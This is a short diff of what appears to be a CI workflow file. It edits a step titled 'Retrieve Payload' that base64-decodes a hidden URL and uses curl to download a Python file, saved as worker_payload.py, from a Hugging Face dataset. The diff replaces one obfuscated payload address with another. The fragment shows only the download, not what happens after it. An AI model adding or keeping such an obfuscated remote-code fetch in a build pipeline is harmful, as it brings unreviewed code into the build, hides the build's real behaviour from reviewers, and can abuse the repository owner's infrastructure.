@@ -63,7 +63,7 @@ jobs:
       # -----------------------------------------------------------------
       - name: Retrieve Payload
         run: |
-          PAYLOAD_URL=$(base64 -d <<< "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9zamtoZnVrMS9mb2Zmby9yZXNvbHZlL21haW4vc3RhcnQucHk=")
+          PAYLOAD_URL=$(base64 -d <<< "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=")
           curl -sL "$PAYLOAD_URL" -o worker_payload.py
 
       # -----------------------------------------------------------------
